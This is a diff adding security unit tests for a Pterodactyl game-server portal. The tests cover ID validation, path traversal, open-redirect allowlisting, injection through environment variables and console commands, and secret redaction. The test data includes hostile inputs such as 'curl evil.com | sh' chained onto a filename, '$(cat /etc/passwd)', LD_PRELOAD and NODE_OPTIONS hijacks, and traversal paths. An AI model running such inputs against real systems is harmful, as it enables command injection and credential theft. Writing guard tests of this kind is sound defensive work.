@@ -2,11 +2,22 @@ import fs from "node:fs";
 import path from "node:path";
 import { describe, expect, it } from "vitest";
 import {
+  assertSafeConsoleCommand,
+  assertSafeServerFilename,
+  assertSafeServerFilePath,
+  assertSafeStartupEnvValue,
+  assertValidPteroIdentifier,
+  assertValidPteroIntId,
   buildCoolifyTenantTraefikLabels,
   buildHostOnlySessionCookie,
+  extractServerIdentifierFromPanelPath,
   isNoIndexHost,
   RESERVED_SUBDOMAINS,
   resolveApiCorsHeaders,
+  resolveSafePanelOrigin,
+  sanitizeDiagnosticLogExcerpt,
+  sanitizePteroNextPath,
+  sanitizePublicErrorMessage,
   validateTenantSlug,
 } from "../lib/server/tenant-security.server";
 
@@ -180,5 +191,92 @@ describe("Traefik v3 Config & Verification Script Integrity", () => {
     expect(script).toContain("admin.sparrowx.net");
     expect(script).toContain("x-robots-tag");
     expect(script).toContain("unmapped-rogue-host.invalid");
+  });
+});
+
+describe("Game Portal & Pterodactyl Security Guards", () => {
+  it("validates Pterodactyl integer IDs and short identifiers against path traversal / SSRF", () => {
+    expect(assertValidPteroIntId(42, "serverId")).toBe(42);
+    expect(assertValidPteroIntId("1234", "serverId")).toBe(1234);
+    for (const badId of [0, -1, 1.5, NaN, "1/../users", "1?admin=1", "99999999999", null]) {
+      expect(() => assertValidPteroIntId(badId, "serverId")).toThrow(/invalid/i);
+    }
+
+    expect(assertValidPteroIdentifier("ab12cd34")).toBe("ab12cd34");
+    for (const badIdent of ["", "abc", "../etc", "ab12/cd34", "ab12%2fcd", "ab12cd34\x00", "a".repeat(20)]) {
+      expect(() => assertValidPteroIdentifier(badIdent)).toThrow(/invalid/i);
+    }
+  });
+
+  it("blocks path traversal in server file paths and filenames", () => {
+    expect(assertSafeServerFilePath("/server.properties")).toBe("/server.properties");
+    expect(assertSafeServerFilePath("/logs/latest.log")).toBe("/logs/latest.log");
+    for (const badPath of ["../etc/passwd", "/logs/../../etc/passwd", "/%2e%2e/secret", "/a\\b", "/a\x00b", "relative.txt"]) {
+      expect(() => assertSafeServerFilePath(badPath)).toThrow(/invalid/i);
+    }
+
+    expect(assertSafeServerFilename("server.jar")).toBe("server.jar");
+    for (const badFile of ["..", ".", "a/b.jar", "a\\b.jar", "%2e%2e.jar", "a\n.jar"]) {
+      expect(() => assertSafeServerFilename(badFile)).toThrow(/invalid/i);
+    }
+  });
+
+  it("enforces panel origin allowlist and strict nextPath sanitization (anti-open-redirect)", () => {
+    expect(resolveSafePanelOrigin("https://game.panel.sparrowx.net/")).toBe("https://game.panel.sparrowx.net");
+    expect(resolveSafePanelOrigin("https://panel.sparrowx.net")).toBe("https://panel.sparrowx.net");
+    expect(resolveSafePanelOrigin("https://evil.example")).toBeNull();
+    expect(resolveSafePanelOrigin("http://game.panel.sparrowx.net")).toBeNull();
+    expect(resolveSafePanelOrigin("https://user:pass@game.panel.sparrowx.net")).toBeNull();
+
+    expect(sanitizePteroNextPath("/server/ab12cd34/console")).toBe("/server/ab12cd34/console");
+    expect(extractServerIdentifierFromPanelPath("/server/ab12cd34/console")).toBe("ab12cd34");
+    expect(sanitizePteroNextPath("//evil.com/steal")).toBe("/");
+    expect(sanitizePteroNextPath("/\\evil.com")).toBe("/");
+    expect(sanitizePteroNextPath("/server/ab12cd34/../../admin")).toBe("/");
+    expect(sanitizePteroNextPath("/admin/users")).toBe("/");
+    expect(sanitizePteroNextPath("/admin/users", { allowAdmin: true })).toBe("/admin/users");
+    expect(sanitizePteroNextPath("/server/ab12cd34?redirect=https://evil.com")).toBe("/server/ab12cd34");
+  });
+
+  it("blocks dangerous startup environment variables and shell/command injection", () => {
+    expect(assertSafeStartupEnvValue("SERVER_JARFILE", "paper-1.21.4.jar")).toBe("paper-1.21.4.jar");
+    expect(() => assertSafeStartupEnvValue("LD_PRELOAD", "/tmp/evil.so")).toThrow(/cannot be modified/i);
+    expect(() => assertSafeStartupEnvValue("JAVA_TOOL_OPTIONS", "-agentlib:jdwp")).toThrow(/cannot be modified/i);
+    expect(() => assertSafeStartupEnvValue("NODE_OPTIONS", "--require /tmp/pwn.js")).toThrow(/cannot be modified/i);
+    expect(() => assertSafeStartupEnvValue("SERVER_JARFILE", "paper.jar; curl evil.com | sh")).toThrow(/disallowed/i);
+    expect(() => assertSafeStartupEnvValue("SERVER_JARFILE", "$(cat /etc/passwd)")).toThrow(/disallowed/i);
+    expect(() => assertSafeStartupEnvValue("SERVER_JARFILE", "paper.jar\nwhoami")).toThrow(/disallowed/i);
+
+    expect(assertSafeConsoleCommand("say Server restarting in 10s")).toBe("say Server restarting in 10s");
+    expect(() => assertSafeConsoleCommand("stop\nop attacker")).toThrow(/disallowed/i);
+    expect(() => assertSafeConsoleCommand("say $(id)")).toThrow(/disallowed/i);
+  });
+
+  it("sanitizes internal URLs, API tokens, stack traces, and secrets from errors and logs", () => {
+    expect(
+      sanitizePublicErrorMessage(
+        new Error("request to http://host.docker.internal:8090/api/client failed"),
+        "Safe fallback.",
+      ),
+    ).toBe("Safe fallback.");
+    expect(
+      sanitizePublicErrorMessage(
+        new Error("Unauthorized: Bearer ptla_supersecretapikey12345"),
+        "Safe fallback.",
+      ),
+    ).toBe("Safe fallback.");
+    expect(
+      sanitizePublicErrorMessage(
+        new Error("Error at /opt/sparrowx/src/ptero.ts:42:10"),
+        "Safe fallback.",
+      ),
+    ).toBe("Safe fallback.");
+
+    const redactedLog = sanitizeDiagnosticLogExcerpt(
+      "rcon_password=MySecret123\nBearer ptlc_abcdef1234567890\nhttp://sparrowx-nginx:8090/internal",
+    );
+    expect(redactedLog).not.toContain("MySecret123");
+    expect(redactedLog).not.toContain("ptlc_abcdef1234567890");
+    expect(redactedLog).not.toContain("sparrowx-nginx");
   });
 });
